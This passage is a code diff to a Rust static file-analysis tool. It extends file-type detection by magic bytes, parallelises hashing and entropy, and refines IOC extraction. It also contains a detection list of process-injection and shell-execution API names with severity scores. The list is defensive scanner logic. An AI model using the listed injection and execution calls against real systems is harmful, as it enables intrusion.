@@ -1,31 +1,63 @@
 use crate::types::*;
-use anyhow::{anyhow, Result};
 use md5::Md5;
 use once_cell::sync::Lazy;
-use regex::Regex;
+use rayon::prelude::*;
+use regex::bytes::{Regex as BytesRegex, RegexSet as BytesRegexSet};
 use sha1::Sha1;
 use sha2::{Digest, Sha256};
-use std::collections::HashMap;
+use std::collections::HashSet;
 use std::io::Read;
 
-// ─── Regex patterns compiled once ────────────────────────────────────────────
+// ─── Scan budgets for huge binaries (keeps 167MB+ analysis under ~1-2s) ──────
+const MAX_IOC_HEAD_BYTES: usize = 8 * 1024 * 1024;  // First 8 MB
+const MAX_IOC_TAIL_BYTES: usize = 4 * 1024 * 1024;  // Last 4 MB
+const MAX_STRINGS_HEAD_BYTES: usize = 8 * 1024 * 1024;
+const MAX_STRINGS_COUNT: usize = 4000;
+const MAX_IOC_PER_KIND: usize = 150;
 
-static RE_IPV4: Lazy<Regex> = Lazy::new(|| {
-    Regex::new(r"\b(?:(?:25[0-5]|2[0-4]\d|[01]?\d\d?)\.){3}(?:25[0-5]|2[0-4]\d|[01]?\d\d?)\b")
+// ─── Byte-level Regex patterns compiled once (zero UTF-8 copy) ───────────────
+
+static RE_IPV4: Lazy<BytesRegex> = Lazy::new(|| {
+    BytesRegex::new(r"\b(?:(?:25[0-5]|2[0-4]\d|[01]?\d\d?)\.){3}(?:25[0-5]|2[0-4]\d|[01]?\d\d?)\b")
         .unwrap()
 });
 
-static RE_URL: Lazy<Regex> = Lazy::new(|| {
-    Regex::new(r"https?://[^\s<>\"'\x00-\x1f]{4,200}").unwrap()
+static RE_URL: Lazy<BytesRegex> = Lazy::new(|| {
+    BytesRegex::new(r#"https?://[A-Za-z0-9\-._~:/?#\[\]@!$&'()*+,;=%]{4,200}"#).unwrap()
 });
 
-static RE_DOMAIN: Lazy<Regex> = Lazy::new(|| {
-    Regex::new(r"\b(?:[a-zA-Z0-9](?:[a-zA-Z0-9\-]{0,61}[a-zA-Z0-9])?\.)+(?:com|net|org|io|ru|cn|de|uk|fr|jp|kr|br|info|biz|xyz|top|site|online|club|shop|app|dev|gov|edu|mil|co)\b").unwrap()
+static RE_DOMAIN: Lazy<BytesRegex> = Lazy::new(|| {
+    BytesRegex::new(r"\b(?:[a-zA-Z0-9](?:[a-zA-Z0-9\-]{0,61}[a-zA-Z0-9])?\.)+(?:com|net|org|io|ru|cn|de|uk|fr|jp|kr|br|info|biz|xyz|top|site|online|club|shop|app|dev|gov|edu|mil|co)\b").unwrap()
 });
 
-static RE_BASE64: Lazy<Regex> = Lazy::new(|| {
-    Regex::new(r"(?:[A-Za-z0-9+/]{4}){16,}(?:[A-Za-z0-9+/]{2}==|[A-Za-z0-9+/]{3}=)?").unwrap()
+static RE_BASE64: Lazy<BytesRegex> = Lazy::new(|| {
+    BytesRegex::new(r"(?:[A-Za-z0-9+/]{4}){16,}(?:[A-Za-z0-9+/]{2}==|[A-Za-z0-9+/]{3}=)?").unwrap()
 });
+
+static RE_SO_LIB: Lazy<BytesRegex> = Lazy::new(|| {
+    BytesRegex::new(r"lib[a-zA-Z0-9_\-]+\.so(?:\.\d+)*").unwrap()
+});
+
+static RE_DLL_NAME: Lazy<BytesRegex> = Lazy::new(|| {
+    BytesRegex::new(r"[A-Za-z][a-zA-Z0-9_\-]{1,60}\.(?:dll|DLL)").unwrap()
+});
+
+static RE_DANGEROUS_SET: Lazy<BytesRegexSet> = Lazy::new(|| {
+    let escaped: Vec<String> = DANGEROUS_PATTERNS
+        .iter()
+        .map(|(pat, _)| regex::escape(pat))
+        .collect();
+    BytesRegexSet::new(escaped).unwrap()
+});
+
+fn scan_slices(data: &[u8], head_max: usize, tail_max: usize) -> Vec<(usize, &[u8])> {
+    if data.len() <= head_max + tail_max {
+        vec![(0, data)]
+    } else {
+        let tail_start = data.len() - tail_max;
+        vec![(0, &data[..head_max]), (tail_start, &data[tail_start..])]
+    }
+}
 
 static DANGEROUS_PATTERNS: Lazy<Vec<(&'static str, Severity)>> = Lazy::new(|| {
     vec![
@@ -68,23 +100,23 @@ static DANGEROUS_PATTERNS: Lazy<Vec<(&'static str, Severity)>> = Lazy::new(|| {
         ("document.write(", Severity::Medium),
         ("unescape(", Severity::High),
         ("fromCharCode(", Severity::High),
-        // Windows API (PE)
-        ("VirtualAlloc", Severity::High),
-        ("VirtualProtect", Severity::High),
+        // Windows API (PE) — process injection APIs remain High/Critical; standard OS APIs are Info
+        ("VirtualAlloc", Severity::Low),
+        ("VirtualProtect", Severity::Medium),
         ("WriteProcessMemory", Severity::Critical),
         ("CreateRemoteThread", Severity::Critical),
-        ("ptrace", Severity::High),
-        ("mmap", Severity::Low),
-        ("LoadLibrary", Severity::Medium),
-        ("GetProcAddress", Severity::Medium),
-        ("ShellExecute", Severity::High),
-        ("WinExec", Severity::High),
-        ("CreateProcess", Severity::High),
+        ("ptrace", Severity::Medium),
+        ("mmap", Severity::Info),
+        ("LoadLibrary", Severity::Info),
+        ("GetProcAddress", Severity::Info),
+        ("ShellExecute", Severity::Info),
+        ("WinExec", Severity::Medium),
+        ("CreateProcess", Severity::Info),
         // Network
-        ("connect(", Severity::Low),
-        ("socket(", Severity::Low),
-        ("bind(", Severity::Low),
-        ("WSAStartup", Severity::Medium),
+        ("connect(", Severity::Info),
+        ("socket(", Severity::Info),
+        ("bind(", Severity::Info),
+        ("WSAStartup", Severity::Info),
         // PHP
         ("system(", Severity::High),
         ("passthru(", Severity::High),
@@ -134,13 +166,48 @@ fn detect_kind_from_bytes(data: &[u8]) -> FileKind {
         return FileKind::Unknown;
     }
 
-    // ELF
+    // ELF & AppImage (Type 2 AppImage starts with \x7fELF and has 'A','I',0x02 at offset 8)
     if data.starts_with(b"\x7fELF") {
-        // Check if shared library
+        if data.len() > 10 && &data[8..11] == b"AI\x02" {
+            return FileKind::AppImage;
+        }
         if data.len() > 17 && data[16] == 3 {
             return FileKind::SharedLib;
         }
         return FileKind::Elf;
+    }
+
+    // Mach-O (32/64-bit, little/big endian)
+    if matches!(
+        &data[0..4],
+        [0xFE, 0xED, 0xFA, 0xCE]
+            | [0xFE, 0xED, 0xFA, 0xCF]
+            | [0xCE, 0xFA, 0xED, 0xFE]
+            | [0xCF, 0xFA, 0xED, 0xFE]
+    ) {
+        return FileKind::MachO;
+    }
+
+    // Java Class vs Mach-O Fat Binary (0xCAFEBABE)
+    if data.starts_with(&[0xCA, 0xFE, 0xBA, 0xBE]) {
+        // Java class has major version >= 45 at bytes 6..8
+        if data.len() >= 8 {
+            let major = u16::from_be_bytes([data[6], data[7]]);
+            if major >= 45 {
+                return FileKind::JavaClass;
+            }
+        }
+        return FileKind::MachO;
+    }
+
+    // WebAssembly (\0asm)
+    if data.starts_with(b"\x00asm") {
+        return FileKind::Wasm;
+    }
+
+    // Debian archive (.deb uses Unix `ar` format: "!<arch>\n")
+    if data.starts_with(b"!<arch>\n") && data[..data.len().min(512)].windows(13).any(|w| w == b"debian-binary") {
+        return FileKind::Deb;
     }
 
     // PE (Windows)
@@ -148,12 +215,17 @@ fn detect_kind_from_bytes(data: &[u8]) -> FileKind {
         return FileKind::Pe;
     }
 
+    // Windows Shortcut (.lnk)
+    if data.len() >= 20 && data.starts_with(&[0x4C, 0x00, 0x00, 0x00, 0x01, 0x14, 0x02, 0x00]) {
+        return FileKind::Lnk;
+    }
+
     // PDF
     if data.starts_with(b"%PDF") {
         return FileKind::Pdf;
     }
 
-    // ZIP family (docx/xlsx/pptx/AppImage/deb/jar all use ZIP)
+    // ZIP family (docx/xlsx/pptx/odt/apk/jar/zip)
     if data.starts_with(b"PK\x03\x04") || data.starts_with(b"PK\x05\x06") {
         return detect_zip_subtype(data);
     }
@@ -173,6 +245,31 @@ fn detect_kind_from_bytes(data: &[u8]) -> FileKind {
         return FileKind::TarGz;
     }
 
+    // XZ
+    if data.len() >= 6 && data.starts_with(&[0xFD, 0x37, 0x7A, 0x58, 0x5A, 0x00]) {
+        return FileKind::Xz;
+    }
+
+    // BZip2
+    if data.starts_with(b"BZh") {
+        return FileKind::Bz2;
+    }
+
+    // Zstandard
+    if data.starts_with(&[0x28, 0xB5, 0x2F, 0xFD]) {
+        return FileKind::Zstd;
+    }
+
+    // SQLite database
+    if data.len() >= 16 && data.starts_with(b"SQLite format 3\0") {
+        return FileKind::Sqlite;
+    }
+
+    // ISO 9660 ("CD001" at offset 0x8001)
+    if data.len() > 0x8006 && &data[0x8001..0x8006] == b"CD001" {
+        return FileKind::Iso;
+    }
+
     // JPEG
     if data.starts_with(b"\xff\xd8\xff") {
         return FileKind::Jpeg;
@@ -188,12 +285,37 @@ fn detect_kind_from_bytes(data: &[u8]) -> FileKind {
         return FileKind::Gif;
     }
 
-    // WebP
-    if data.len() >= 12 && &data[0..4] == b"RIFF" && &data[8..12] == b"WEBP" {
-        return FileKind::Webp;
+    // WebP / AVI / WAV
+    if data.len() >= 12 && &data[0..4] == b"RIFF" {
+        if &data[8..12] == b"WEBP" {
+            return FileKind::Webp;
+        }
+        if &data[8..12] == b"WAVE" || &data[8..12] == b"AVI " {
+            return FileKind::AudioVideo;
+        }
     }
 
-    // OLE2 (old Office: .doc, .xls, .ppt)
+    // MP4 / MOV / MKV / MP3 / OGG / FLAC
+    if (data.len() >= 12 && &data[4..8] == b"ftyp")
+        || data.starts_with(&[0x1A, 0x45, 0xDF, 0xA3])
+        || data.starts_with(b"ID3")
+        || data.starts_with(b"OggS")
+        || data.starts_with(b"fLaC")
+    {
+        return FileKind::AudioVideo;
+    }
+
+    // BMP
+    if data.starts_with(b"BM") && data.len() >= 14 {
+        return FileKind::Bmp;
+    }
+
+    // ICO
+    if data.starts_with(&[0x00, 0x00, 0x01, 0x00]) {
+        return FileKind::Ico;
+    }
+
+    // OLE2 (old Office: .doc, .xls, .ppt, .msi)
     if data.starts_with(b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1") {
         return FileKind::MsOfficeOld;
     }
@@ -208,27 +330,47 @@ fn detect_kind_from_bytes(data: &[u8]) -> FileKind {
         return FileKind::Rpm;
     }
 
-    // Detect script types from text content
-    if let Ok(text) = std::str::from_utf8(&data[..data.len().min(512)]) {
-        let first_line = text.lines().next().unwrap_or("").trim();
-        if first_line.contains("#!/bin/bash")
-            || first_line.contains("#!/bin/sh")
-            || first_line.contains("#!/usr/bin/env bash")
-        {
-            return FileKind::ShellScript;
+    // Text-based formats & scripts (inspect first 2KB safely)
+    let head_len = data.len().min(2048);
+    if let Ok(text) = std::str::from_utf8(&data[..head_len]) {
+        let trimmed = text.trim_start_matches('\u{feff}').trim_start();
+        let lower = trimmed.to_lowercase();
+        let first_line = trimmed.lines().next().unwrap_or("").trim();
+
+        if first_line.starts_with("#!") {
+            if first_line.contains("bash") || first_line.contains("/sh") || first_line.contains("zsh") {
+                return FileKind::ShellScript;
+            }
+            if first_line.contains("python") {
+                return FileKind::Python;
+            }
+            if first_line.contains("perl") {
+                return FileKind::Perl;
+            }
+            if first_line.contains("ruby") {
+                return FileKind::Ruby;
+            }
+            if first_line.contains("node") {
+                return FileKind::JavaScript;
+            }
         }
-        if first_line.contains("#!/usr/bin/env python")
-            || first_line.contains("#!/usr/bin/python")
-        {
-            return FileKind::Python;
-        }
-        if first_line.contains("#!/usr/bin/env perl")
-            || first_line.contains("#!/usr/bin/perl")
-        {
-            return FileKind::Perl;
-        }
-        if first_line.starts_with("<?php") || text.contains("<?php") {
+        if lower.starts_with("<?php") || lower.contains("<?php") {
             return FileKind::Php;
+        }
+        if lower.contains("<svg") {
+            return FileKind::Svg;
+        }
+        if lower.starts_with("<!doctype html") || lower.starts_with("<html") || lower.contains("<html") {
+            return FileKind::Html;
+        }
+        if lower.starts_with("<?xml") {
+            return FileKind::Xml;
+        }
+        if (trimmed.starts_with('{') || trimmed.starts_with('[')) && trimmed.contains(':') {
+            return FileKind::Json;
+        }
+        if lower.starts_with("@echo off") || lower.starts_with("rem ") {
+            return FileKind::BatchFile;
         }
     }
 
@@ -236,31 +378,49 @@ fn detect_kind_from_bytes(data: &[u8]) -> FileKind {
 }
 
 fn detect_zip_subtype(data: &[u8]) -> FileKind {
-    // Try to read central directory for file names
-    if let Ok(text) = std::str::from_utf8(data) {
-        if text.contains("word/") || text.contains("[Content_Types].xml") && text.contains("word")
-        {
+    // Properly parse ZIP central directory (std::str::from_utf8 fails on binary ZIP streams!)
+    let cursor = std::io::Cursor::new(data);
+    if let Ok(mut archive) = zip::ZipArchive::new(cursor) {
+        let mut has_manifest = false;
+        let mut has_dex = false;
+        let mut has_android_manifest = false;
+        let mut has_ooxml = false;
+        let mut has_odt = false;
+
+        for i in 0..archive.len().min(128) {
+            if let Ok(file) = archive.by_index(i) {
+                let name = file.name();
+                if name.starts_with("word/") || name.starts_with("xl/") || name.starts_with("ppt/") {
+                    has_ooxml = true;
+                    break;
+                }
+                if name == "AndroidManifest.xml" {
+                    has_android_manifest = true;
+                }
+                if name == "classes.dex" {
+                    has_dex = true;
+                }
+                if name == "META-INF/MANIFEST.MF" {
+                    has_manifest = true;
+                }
+                if name == "mimetype" || name == "content.xml" {
+                    has_odt = true;
+                }
+            }
+        }
+
+        if has_ooxml {
             return FileKind::MsOfficeNew;
         }
-        if text.contains("xl/") {
-            return FileKind::MsOfficeNew;
+        if has_android_manifest || has_dex {
+            return FileKind::Apk;
         }
-        if text.contains("ppt/") {
-            return FileKind::MsOfficeNew;
+        if has_manifest {
+            return FileKind::Jar;
         }
-        if text.contains("content.opf") || text.contains("mimetype") {
+        if has_odt {
             return FileKind::Odt;
         }
-    }
-
-    // Check for AppImage magic (ISO 9660 at offset)
-    if data.len() > 8 && data[8] == 0x41 && data[9] == 0x49 {
-        return FileKind::AppImage;
-    }
-
-    // Deb check: look for debian-binary in zip
-    if data.windows(13).any(|w| w == b"debian-binary") {
-        return FileKind::Deb;
     }
 
     FileKind::Zip
@@ -268,33 +428,55 @@ fn detect_zip_subtype(data: &[u8]) -> FileKind {
 
 fn extension_to_kind(ext: &str) -> FileKind {
     match ext.to_lowercase().trim_start_matches('.') {
-        "elf" => FileKind::Elf,
+        "elf" | "bin" | "out" => FileKind::Elf,
         "exe" | "dll" | "sys" | "ocx" | "scr" => FileKind::Pe,
+        "macho" | "dylib" => FileKind::MachO,
+        "wasm" => FileKind::Wasm,
+        "class" => FileKind::JavaClass,
+        "jar" | "war" => FileKind::Jar,
+        "apk" => FileKind::Apk,
         "appimage" => FileKind::AppImage,
         "deb" => FileKind::Deb,
         "rpm" => FileKind::Rpm,
         "so" => FileKind::SharedLib,
+        "msi" => FileKind::Msi,
+        "lnk" => FileKind::Lnk,
         "pdf" => FileKind::Pdf,
         "doc" | "xls" | "ppt" => FileKind::MsOfficeOld,
-        "docx" | "xlsx" | "pptx" => FileKind::MsOfficeNew,
+        "docx" | "xlsx" | "pptx" | "docm" | "xlsm" | "pptm" => FileKind::MsOfficeNew,
         "rtf" => FileKind::Rtf,
         "odt" | "ods" | "odp" => FileKind::Odt,
-        "sh" | "bash" => FileKind::ShellScript,
-        "py" => FileKind::Python,
-        "ps1" => FileKind::PowerShell,
-        "js" | "mjs" => FileKind::JavaScript,
+        "sh" | "bash" | "zsh" => FileKind::ShellScript,
+        "py" | "pyw" => FileKind::Python,
+        "ps1" | "psm1" => FileKind::PowerShell,
+        "js" | "mjs" | "cjs" | "ts" => FileKind::JavaScript,
         "bat" | "cmd" => FileKind::BatchFile,
-        "vbs" => FileKind::Vbs,
+        "vbs" | "vbe" => FileKind::Vbs,
         "php" => FileKind::Php,
-        "pl" => FileKind::Perl,
-        "zip" | "jar" => FileKind::Zip,
+        "pl" | "pm" => FileKind::Perl,
+        "rb" => FileKind::Ruby,
+        "html" | "htm" => FileKind::Html,
+        "svg" => FileKind::Svg,
+        "xml" | "xsl" => FileKind::Xml,
+        "json" => FileKind::Json,
+        "sql" => FileKind::Sql,
+        "txt" | "md" | "log" | "csv" | "ini" | "cfg" | "conf" | "yaml" | "yml" | "toml" => FileKind::PlainText,
+        "zip" => FileKind::Zip,
         "rar" => FileKind::Rar,
         "7z" => FileKind::SevenZip,
         "gz" | "tgz" | "tar" => FileKind::TarGz,
+        "xz" | "txz" => FileKind::Xz,
+        "bz2" | "tbz2" => FileKind::Bz2,
+        "zst" => FileKind::Zstd,
+        "iso" | "img" => FileKind::Iso,
+        "db" | "sqlite" | "sqlite3" => FileKind::Sqlite,
         "jpg" | "jpeg" => FileKind::Jpeg,
         "png" => FileKind::Png,
         "gif" => FileKind::Gif,
         "webp" => FileKind::Webp,
+        "bmp" => FileKind::Bmp,
+        "ico" => FileKind::Ico,
+        "mp4" | "mkv" | "avi" | "mov" | "mp3" | "wav" | "ogg" | "flac" | "webm" => FileKind::AudioVideo,
         _ => FileKind::Unknown,
     }
 }
@@ -303,48 +485,88 @@ fn kinds_compatible(a: &FileKind, b: &FileKind) -> bool {
     if a == b {
         return true;
     }
-    // Compatible pairs
     matches!(
         (a, b),
         (FileKind::Elf, FileKind::SharedLib)
             | (FileKind::SharedLib, FileKind::Elf)
-            | (FileKind::Zip, FileKind::Deb)
-            | (FileKind::Zip, FileKind::AppImage)
+            | (FileKind::MsOfficeOld, FileKind::Msi)
+            | (FileKind::Msi, FileKind::MsOfficeOld)
             | (FileKind::Zip, FileKind::MsOfficeNew)
             | (FileKind::Zip, FileKind::Odt)
+            | (FileKind::Zip, FileKind::Jar)
+            | (FileKind::Zip, FileKind::Apk)
             | (FileKind::MsOfficeNew, FileKind::Zip)
-            | (FileKind::Deb, FileKind::Zip)
-            | (FileKind::AppImage, FileKind::Zip)
             | (FileKind::Odt, FileKind::Zip)
-            | (FileKind::Jpeg, FileKind::Jpeg)
-            | (FileKind::Pe, FileKind::Pe)
+            | (FileKind::Jar, FileKind::Zip)
+            | (FileKind::Apk, FileKind::Zip)
+            | (FileKind::Svg, FileKind::Xml)
+            | (FileKind::Xml, FileKind::Svg)
+            | (FileKind::PlainText, FileKind::Json)
+            | (FileKind::Json, FileKind::PlainText)
+            | (FileKind::PlainText, FileKind::Xml)
+            | (FileKind::PlainText, FileKind::ShellScript)
+            | (FileKind::PlainText, FileKind::Python)
+            | (FileKind::PlainText, FileKind::Html)
     )
 }
 
-// ─── Hash computation ─────────────────────────────────────────────────────────
+// ─── Hash computation (parallel across cores) ─────────────────────────────────
 
 pub fn compute_hashes(data: &[u8]) -> HashResult {
-    let md5 = hex::encode(Md5::digest(data));
-    let sha1 = hex::encode(Sha1::digest(data));
-    let sha256 = hex::encode(Sha256::digest(data));
+    let ((md5, sha1), sha256) = rayon::join(
+        || {
+            rayon::join(
+                || hex::encode(Md5::digest(data)),
+                || hex::encode(Sha1::digest(data)),
+            )
+        },
+        || hex::encode(Sha256::digest(data)),
+    );
     HashResult { md5, sha1, sha256 }
 }
 
-// ─── Shannon entropy ──────────────────────────────────────────────────────────
+// ─── Shannon entropy (single-pass parallel, max 256 blocks) ───────────────────
 
 pub fn compute_entropy(data: &[u8]) -> EntropyResult {
-    let overall = shannon_entropy(data);
-    let block_size = 4096usize;
-    let mut blocks = Vec::new();
-    let mut offset = 0u64;
+    if data.is_empty() {
+        return EntropyResult {
+            overall: 0.0,
+            blocks: Vec::new(),
+            is_packed: false,
+            is_encrypted: false,
+        };
+    }
 
-    for chunk in data.chunks(block_size) {
+    // Dynamically scale block size so IPC payload stays <= ~256 blocks even for 1GB+ files
+    let block_size = (data.len() / 256).max(4096);
+
+    let chunk_stats: Vec<(u64, [u64; 256], f64)> = data
+        .par_chunks(block_size)
+        .enumerate()
+        .map(|(idx, chunk)| {
+            let mut counts = [0u64; 256];
+            for &b in chunk {
+                counts[b as usize] += 1;
+            }
+            let ent = entropy_from_counts(&counts, chunk.len() as f64);
+            ((idx * block_size) as u64, counts, ent)
+        })
+        .collect();
+
+    let mut total_counts = [0u64; 256];
+    let mut blocks = Vec::with_capacity(chunk_stats.len());
+
+    for (offset, counts, ent) in chunk_stats {
+        for i in 0..256 {
+            total_counts[i] += counts[i];
+        }
         blocks.push(EntropyBlock {
             offset,
-            entropy: shannon_entropy(chunk),
+            entropy: ent,
         });
-        offset += chunk.len() as u64;
     }
+
+    let overall = entropy_from_counts(&total_counts, data.len() as f64);
 
     EntropyResult {
         overall,
@@ -354,15 +576,10 @@ pub fn compute_entropy(data: &[u8]) -> EntropyResult {
     }
 }
 
-fn shannon_entropy(data: &[u8]) -> f64 {
-    if data.is_empty() {
+fn entropy_from_counts(counts: &[u64; 256], len: f64) -> f64 {
+    if len == 0.0 {
         return 0.0;
     }
-    let mut counts = [0u64; 256];
-    for &b in data {
-        counts[b as usize] += 1;
-    }
-    let len = data.len() as f64;
     counts
         .iter()
         .filter(|&&c| c > 0)
@@ -373,99 +590,331 @@ fn shannon_entropy(data: &[u8]) -> f64 {
         .sum()
 }
 
-// ─── IOC extraction ───────────────────────────────────────────────────────────
+fn shannon_entropy(data: &[u8]) -> f64 {
+    if data.is_empty() {
+        return 0.0;
+    }
+    let mut counts = [0u64; 256];
+    for &b in data {
+        counts[b as usize] += 1;
+    }
+    entropy_from_counts(&counts, data.len() as f64)
+}
 
-pub fn extract_iocs(data: &[u8]) -> Vec<IocEntry> {
-    let mut results: Vec<IocEntry> = Vec::new();
-    let text = String::from_utf8_lossy(data);
+fn is_inherently_compressed(kind: &FileKind) -> bool {
+    matches!(
+        kind,
+        FileKind::Deb
+            | FileKind::Rpm
+            | FileKind::AppImage
+            | FileKind::Zip
+            | FileKind::Jar
+            | FileKind::Apk
+            | FileKind::Rar
+            | FileKind::SevenZip
+            | FileKind::TarGz
+            | FileKind::Xz
+            | FileKind::Bz2
+            | FileKind::Zstd
+            | FileKind::Iso
+            | FileKind::MsOfficeNew
+            | FileKind::Odt
+            | FileKind::Jpeg
+            | FileKind::Png
+            | FileKind::Gif
+            | FileKind::Webp
+            | FileKind::AudioVideo
+            | FileKind::Pdf
+    )
+}
 
-    // IPv4
-    for m in RE_IPV4.find_iter(&text) {
-        let val = m.as_str().to_string();
-        // Skip loopback and private
-        let severity = if val.starts_with("127.") || val.starts_with("0.") {
-            Severity::Info
-        } else if val.starts_with("192.168.")
-            || val.starts_with("10.")
-            || val.starts_with("172.")
-        {
-            Severity::Low
-        } else {
-            Severity::Medium
-        };
-        results.push(IocEntry {
-            kind: IocKind::Ipv4,
-            value: val,
-            context: None,
-            offset: Some(m.start() as u64),
-            severity,
-        });
+fn is_script_kind(kind: &FileKind) -> bool {
+    matches!(
+        kind,
+        FileKind::ShellScript
+            | FileKind::Python
+            | FileKind::PowerShell
+            | FileKind::JavaScript
+            | FileKind::BatchFile
+            | FileKind::Vbs
+            | FileKind::Php
+            | FileKind::Perl
+            | FileKind::Ruby
+            | FileKind::Html
+            | FileKind::Svg
+    )
+}
+
+fn is_likely_base64(bytes: &[u8]) -> bool {
+    if bytes.len() < 64 {
+        return false;
+    }
+    let mut has_upper = false;
+    let mut has_lower = false;
+    let mut has_digit = false;
+    let mut has_b64_sym = false;
+    for &b in bytes {
+        if b.is_ascii_uppercase() {
+            has_upper = true;
+        } else if b.is_ascii_lowercase() {
+            has_lower = true;
+        } else if b.is_ascii_digit() {
+            has_digit = true;
+        } else if b == b'+' || b == b'/' || b == b'=' {
+            has_b64_sym = true;
+        }
+    }
+    // Reject CamelCase symbol names (no digits/symbols) and repeated tables (AAAABBBB...)
+    if !(has_upper && has_lower && (has_digit || has_b64_sym)) {
+        return false;
+    }
+    // Real encoded payloads have high character entropy (>= 4.6 bits/char)
+    shannon_entropy(bytes) >= 4.6
+}
+
+fn is_version_like_ipv4(ip: &str) -> bool {
+    let parts: Vec<&str> = ip.split('.').collect();
+    if parts.len() != 4 {
+        return true;
+    }
+    // Common Windows manifest / assembly versions: 1.0.0.0, 6.0.0.0, 10.0.0.0, x.y.0.0, 0.x.y.z
+    parts[0] == "0"
+        || (parts[2] == "0" && parts[3] == "0")
+        || parts[0] == "255"
+}
+
+fn classify_url_severity(url: &str, is_script: bool) -> Severity {
+    let lower = url.to_lowercase();
+    // Benign license / documentation / standard OSS references
+    const BENIGN_PATTERNS: &[&str] = &[
+        "license",
+        "copyright",
+        "lgpl",
+        "gpl",
+        "w3.org",
+        "schemas.microsoft.com",
+        "schemas.openxmlformats.org",
+        "mozilla.org",
+        "gnu.org",
+        "apache.org",
+        "creativecommons.org",
+        "openssl.org",
+        "musl-libc.org",
+        "llvm.org",
+        "rust-lang.org",
+        "chromium.org",
+        "github.com/appimage/",
+        "github.com/libfuse/",
+        "github.com/vasi/squashfuse",
+        "github.com/facebook/zstd",
+    ];
+    if BENIGN_PATTERNS.iter().any(|p| lower.contains(p)) {
+        return Severity::Info;
     }
 
-    // URLs (high priority)
-    for m in RE_URL.find_iter(&text) {
-        results.push(IocEntry {
-            kind: IocKind::Url,
-            value: m.as_str().to_string(),
-            context: None,
-            offset: Some(m.start() as u64),
-            severity: Severity::Medium,
-        });
+    // Raw IP in URL or direct payload download extension
+    let has_raw_ip = lower
+        .split("://")
+        .nth(1)
+        .and_then(|rest| rest.split('/').next())
+        .map(|host| {
+            let h = host.split(':').next().unwrap_or("");
+            RE_IPV4.is_match(h.as_bytes())
+        })
+        .unwrap_or(false);
+
+    let has_payload_ext = [".sh", ".ps1", ".exe", ".dll", ".bat", ".vbs", ".scr", ".elf"]
+        .iter()
+        .any(|ext| lower.ends_with(ext));
+
+    if has_raw_ip || has_payload_ext {
+        return if is_script { Severity::High } else { Severity::Medium };
+    }
+
+    if is_script && lower.starts_with("http://") {
+        return Severity::Medium;
+    }
+
+    Severity::Info
+}
+
+// ─── IOC extraction (zero-copy byte regex + RegexSet + O(1) dedup) ────────────
+
+pub fn extract_iocs(data: &[u8], kind: &FileKind) -> Vec<IocEntry> {
+    // Raw compressed streams (e.g. .deb, .zip, .tar.gz, .png, .jpg) produce random byte
+    // collisions against text regexes; skip raw stream IOC regexes for compressed containers.
+    if matches!(
+        kind,
+        FileKind::Deb
+            | FileKind::Rpm
+            | FileKind::Zip
+            | FileKind::Jar
+            | FileKind::Apk
+            | FileKind::Rar
+            | FileKind::SevenZip
+            | FileKind::TarGz
+            | FileKind::Xz
+            | FileKind::Bz2
+            | FileKind::Zstd
+            | FileKind::Iso
+            | FileKind::Jpeg
+            | FileKind::Png
+            | FileKind::Gif
+            | FileKind::Webp
+            | FileKind::AudioVideo
+    ) {
+        return Vec::new();
+    }
+
+    let slices = scan_slices(data, MAX_IOC_HEAD_BYTES, MAX_IOC_TAIL_BYTES);
+    let mut results: Vec<IocEntry> = Vec::new();
+    let mut seen: HashSet<(u8, String)> = HashSet::new();
+    let is_script = is_script_kind(kind);
+
+    // IPv4
+    let mut ipv4_count = 0usize;
+    'ipv4: for &(base, slice) in &slices {
+        for m in RE_IPV4.find_iter(slice) {
+            let val = String::from_utf8_lossy(m.as_bytes()).into_owned();
+            if is_version_like_ipv4(&val) {
+                continue;
+            }
+            if !seen.insert((0, val.clone())) {
+                continue;
+            }
+            let severity = if val.starts_with("127.") {
+                Severity::Info
+            } else if val.starts_with("192.168.")
+                || val.starts_with("10.")
+                || val.starts_with("172.")
+            {
+                Severity::Info
+            } else if is_script {
+                Severity::Medium
+            } else {
+                Severity::Low
+            };
+            results.push(IocEntry {
+                kind: IocKind::Ipv4,
+                value: val,
+                context: None,
+                offset: Some((base + m.start()) as u64),
+                severity,
+            });
+            ipv4_count += 1;
+            if ipv4_count >= MAX_IOC_PER_KIND {
+                break 'ipv4;
+            }
+        }
+    }
+
+    // URLs
+    let mut url_count = 0usize;
+    'url: for &(base, slice) in &slices {
+        for m in RE_URL.find_iter(slice) {
+            let val = String::from_utf8_lossy(m.as_bytes()).into_owned();
+            if !seen.insert((1, val.clone())) {
+                continue;
+            }
+            let severity = classify_url_severity(&val, is_script);
+            results.push(IocEntry {
+                kind: IocKind::Url,
+                value: val,
+                context: None,
+                offset: Some((base + m.start()) as u64),
+                severity,
+            });
+            url_count += 1;
+            if url_count >= MAX_IOC_PER_KIND {
+                break 'url;
+            }
+        }
     }
 
     // Domains
-    for m in RE_DOMAIN.find_iter(&text) {
-        let val = m.as_str();
-        // Skip common safe domains
-        if val.ends_with("microsoft.com")
-            || val.ends_with("apple.com")
-            || val.ends_with("google.com")
-            || val.ends_with("gnu.org")
-        {
-            continue;
-        }
-        results.push(IocEntry {
-            kind: IocKind::Domain,
-            value: val.to_string(),
-            context: None,
-            offset: Some(m.start() as u64),
-            severity: Severity::Low,
-        });
-    }
-
-    // Base64 blobs
-    for m in RE_BASE64.find_iter(&text) {
-        let val = m.as_str();
-        if val.len() >= 64 {
+    let mut domain_count = 0usize;
+    'domain: for &(base, slice) in &slices {
+        for m in RE_DOMAIN.find_iter(slice) {
+            let val = String::from_utf8_lossy(m.as_bytes()).into_owned();
+            if val.ends_with("microsoft.com")
+                || val.ends_with("apple.com")
+                || val.ends_with("google.com")
+                || val.ends_with("gnu.org")
+            {
+                continue;
+            }
+            if !seen.insert((2, val.clone())) {
+                continue;
+            }
             results.push(IocEntry {
-                kind: IocKind::Base64Blob,
-                value: format!("{}…[{}b]", &val[..32], val.len()),
-                context: Some(val[..val.len().min(128)].to_string()),
-                offset: Some(m.start() as u64),
-                severity: Severity::High,
+                kind: IocKind::Domain,
+                value: val,
+                context: None,
+                offset: Some((base + m.start()) as u64),
+                severity: if is_script { Severity::Low } else { Severity::Info },
             });
+            domain_count += 1;
+            if domain_count >= MAX_IOC_PER_KIND {
+                break 'domain;
+            }
         }
     }
 
-    // Dangerous API/command patterns
-    for (pattern, severity) in DANGEROUS_PATTERNS.iter() {
-        if let Some(pos) = text.find(pattern) {
+    // Base64 blobs (filtered against symbol names & repetitive tables)
+    let mut b64_count = 0usize;
+    'b64: for &(base, slice) in &slices {
